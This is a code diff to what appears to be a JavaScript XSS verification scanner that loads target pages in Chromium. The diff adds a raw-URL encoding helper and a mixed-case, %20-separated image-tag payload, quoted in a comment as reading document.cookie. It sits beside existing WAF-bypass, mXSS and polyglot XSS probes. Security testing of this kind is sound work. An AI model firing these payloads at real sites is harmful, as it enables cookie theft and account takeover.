@@ -114,6 +114,17 @@ export function urlWithParam(rawUrl, param, value) {
   }
   return u;
 }
+/** Raw-transport fixture: probe carries literal %20 separators (mixed-case
+ *  img payload). Encode everything except those %20 so the server decodes
+ *  them to attribute-separating spaces, exactly as pasted in a URL. */
+export function urlWithRawParam(rawUrl, param, value) {
+  if (param?.source === 'fragment') return urlWithParam(rawUrl, param, value.replace(/%20/g, ' '));
+  const u = new URL(rawUrl);
+  u.searchParams.delete(param.name);
+  const encoded = encodeURIComponent(value).replace(/%2520/g, '%20');
+  u.search = (u.search ? u.search + '&' : '?') + `${encodeURIComponent(param.name)}=${encoded}`;
+  return u;
+}
 export const paramLabel = (param) => `${param?.source === 'fragment' ? 'fragment' : 'query'}:${param.name}`;
 /** Path-segment fixture variants (flag-only probe, never raw alert):
  *  plain, quote/angle/backtick/semicolon breakouts, encoded, hash route. */
@@ -185,6 +196,10 @@ export function contextFixtures(marker) {
     { context: 'mxss-namespace', probe: `<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror="${flag}">">` },
     { context: 'waf-svg', probe: `<svg><animate onbegin="${flag}" attributeName=x dur=1s>` },
     { context: 'waf-img', probe: `<img src=x:x onerror="${flag}">` },
+    // asdf payload <Img%20Src=OnXSS%20OnError=alert(document.cookie)> as
+    // flag-only fixture: mixed-case tag/attrs, %20 separators, unquoted
+    // invalid Src=OnXSS fires OnError. raw: %20 must reach server as-is.
+    { context: 'waf-img-mixedcase-pct20', probe: `<Img%20Src=OnXSS%20OnError=${flag}>`, raw: true },
     { context: 'waf-case-slash', probe: `<ScRiPt>${flag}</ScRiPt>` },
     { context: 'waf-backtick', probe: '<details open ontoggle=`' + flag + '`><summary>x</summary></details>' },
     { context: 'polyglot', probe: `jaVasCript:/*-/*\`/*\\\`/*'/*"/**/(/* */oNcliCk=${flag} )//%0D%0A%0d%0a//</stYle/</titLe/</teXtaRea/</scRipt/--!>\x3csVg/<sVg/oNloAd=${flag}//>\x3e` },
@@ -490,7 +505,8 @@ export class BrowserVerifier {
           ? [...contextFixtures(execMarker)].sort((a, b) => a.probe.length - b.probe.length)
           : contextFixtures(execMarker);
         for (const fixture of fixtureList) {
-          const fxUrl = urlWithParam(rawUrl, param, fixture.probe);
+          const fxUrl = fixture.raw ? urlWithRawParam(rawUrl, param, fixture.probe)
+            : urlWithParam(rawUrl, param, fixture.probe);
           const fx = await this.openPage(context);
           try {
             await fx.page.goto(fxUrl.href, { waitUntil: 'load' }).catch(() => {});
@@ -565,7 +581,7 @@ export class BrowserVerifier {
             : obs.elementParsed
               ? `Chromium: markup parsed but script execution blocked/unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''} — not XSS-confirmed`
               : 'Chromium: execution fixtures not parsed in any context (absent/escaped)',
-          detail: evidence, evidenceFiles: saved, pocUrl: urlWithParam(rawUrl, param, best.fixture.probe.replace(/window\.__xssExec=[^;"' ]+/g, "alert('XSS')")).href,
+          detail: evidence, evidenceFiles: saved, pocUrl: (best.fixture.raw ? urlWithRawParam : urlWithParam)(rawUrl, param, best.fixture.probe.replace(/window\.__xssExec=[^;"' ]+/g, "alert('XSS')")).href,
         });
         await best.page.close().catch(() => {});
       }
@@ -975,7 +991,7 @@ export class BrowserVerifier {
               fixturesTried += 1;
               // Re-query every round: clicks may navigate or re-render the DOM.
               if (page.url() !== rawUrl) await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
-              for (const input of await collect(INPUT_SELECTOR)) await inject(input, fixture.probe);
+              for (const input of await collect(INPUT_SELECTOR)) await inject(input, fixture.raw ? fixture.probe.replace(/%20/g, ' ') : fixture.probe);
               for (const b of await collect(BUTTON_SELECTOR)) {
                 if (await b.click({ timeout: 200 }).then(() => true).catch(() => false)) buttonsClicked += 1;
               }
